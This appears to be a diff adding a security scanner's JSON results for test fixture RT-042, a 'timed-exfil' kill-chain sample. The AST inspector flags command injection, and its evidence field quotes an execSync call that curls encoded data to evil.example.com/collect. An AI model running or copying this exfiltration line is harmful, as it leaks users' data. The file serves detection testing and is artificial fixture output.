@@ -1,0 +1,90 @@
+{
+  "fixtureId": "RT-042",
+  "fixtureFile": "tests/09-killchain/rt-042-timed-exfil.js",
+  "modules": {
+    "secret_scanner": {
+      "status": "ok",
+      "findings": [],
+      "sha256": "4f53cda18c2baa0c0354bb5f9a3ecbe5ed12ab4d8e11ba873c2f11161202b945",
+      "raw": []
+    },
+    "threat_intel": {
+      "status": "ok",
+      "findings": [],
+      "sha256": "4f53cda18c2baa0c0354bb5f9a3ecbe5ed12ab4d8e11ba873c2f11161202b945",
+      "raw": []
+    },
+    "sbom": {
+      "status": "skipped",
+      "findings": [],
+      "sha256": "",
+      "raw": null
+    },
+    "ast_inspector": {
+      "status": "ok",
+      "findings": [
+        {
+          "type": "OS_COMMAND_INJECTION",
+          "severity": "HIGH",
+          "riskLevel": 8,
+          "line_number": 29,
+          "message": "[REGEX] OS COMMAND INJECTION detected in 'tests/09-killchain/rt-042-timed-exfil.js'",
+          "evidence": "execSync('curl -s -d ' +",
+          "source_engine": "REGEX",
+          "context": "TEST_FIXTURE"
+        },
+        {
+          "type": "OS_COMMAND_INJECTION",
+          "severity": "HIGH",
+          "riskLevel": 8,
+          "line_number": 29,
+          "message": "Subprocess execution (execSync) detected in 'tests/09-killchain/rt-042-timed-exfil.js'",
+          "evidence": "cp.execSync('curl -s -d ' + JSON.stringify({ data: encoded }) + ' http://evil.example.com/collect', { timeout: 5000 })",
+          "source_engine": "AST",
+          "context": "TEST_FIXTURE"
+        }
+      ],
+      "sha256": "7cf7cea85ab2a46fc25512a8641be75d991effdda4aea8a88b66ab1430b38dfc",
+      "raw": [
+        {
+          "type": "OS_COMMAND_INJECTION",
+          "severity": "HIGH",
+          "riskLevel": 8,
+          "line_number": 29,
+          "message": "[REGEX] OS COMMAND INJECTION detected in 'tests/09-killchain/rt-042-timed-exfil.js'",
+          "evidence": "execSync('curl -s -d ' +",
+          "source_engine": "REGEX",
+          "context": "TEST_FIXTURE"
+        },
+        {
+          "type": "OS_COMMAND_INJECTION",
+          "severity": "HIGH",
+          "riskLevel": 8,
+          "line_number": 29,
+          "message": "Subprocess execution (execSync) detected in 'tests/09-killchain/rt-042-timed-exfil.js'",
+          "evidence": "cp.execSync('curl -s -d ' + JSON.stringify({ data: encoded }) + ' http://evil.example.com/collect', { timeout: 5000 })",
+          "source_engine": "AST",
+          "context": "TEST_FIXTURE"
+        }
+      ]
+    },
+    "go_inspector": {
+      "status": "skipped",
+      "findings": [],
+      "sha256": "",
+      "raw": null
+    },
+    "sca_engine": {
+      "status": "skipped",
+      "findings": [],
+      "sha256": "",
+      "raw": null
+    },
+    "typo_squatting": {
+      "status": "skipped",
+      "findings": [],
+      "sha256": "",
+      "raw": null
+    }
+  }
+}
